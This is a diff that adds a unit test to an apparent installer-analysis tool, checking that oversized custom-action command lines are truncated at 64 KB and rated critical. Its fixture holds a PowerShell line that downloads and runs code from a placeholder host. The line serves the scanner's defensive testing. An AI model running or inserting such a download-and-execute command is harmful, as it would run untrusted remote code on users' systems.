@@ -141,3 +141,23 @@ test('hostile: a 10 MB custom-action command line is cut at the cap, and said', 
   assert.match(a.note, new RegExp('the command line is cut at 65,536 of ' + big.length.toLocaleString('en-US') + ' characters'));
   assert.equal(a.severity, 'critical');
 });
+
+test('hostile: 5,000 set-property rows sharing one 120 KB string build no string past the cap', () => {
+  const big = 'powershell -c "iex(iwr http://q.example.invalid/a)" ' + 'B'.repeat(120 * 1000);
+  const rows = [{ Action: 'RunPayload', Type: 0x0C01, Source: 'WixCA', Target: 'WixQuietExec64' }];
+  for (let i = 0; i < 5000; i++) rows.push({ Action: 'Set' + i, Type: 0x33, Source: 'RunPayload', Target: big });
+  const ctx = { props: new Map(), binaries: new Map(), rows, helperCache: new Map() };
+  const t0 = Date.now();
+  const a = r._assessCustomAction(rows[0], ctx);
+  assert.ok(Date.now() - t0 < 5000, 'time ' + (Date.now() - t0));
+  assert.equal(a.command.length, 64 * 1024);
+  assert.equal(a.severity, 'critical');
+  const whole = 5000 * big.length + 4999 * 3;
+  assert.match(a.note, new RegExp('the command line is cut at 65,536 of ' + whole.toLocaleString('en-US') + ' characters'));
+  // The same through a script property and a program's arguments.
+  const s = r._assessCustomAction({ Action: 'Js', Type: 0x35, Source: 'RunPayload', Target: '' }, ctx);
+  assert.ok(s.script && s.script.text.length <= 64 * 1024 + 3);
+  const p = r._assessCustomAction({ Action: 'Exe', Type: 0x32, Source: 'P', Target: big }, Object.assign({}, ctx, { props: new Map([['P', big]]) }));
+  assert.equal(p.command.length, 64 * 1024);
+  assert.match(p.note, new RegExp('of ' + (2 * big.length + 1).toLocaleString('en-US') + ' characters'));
+});
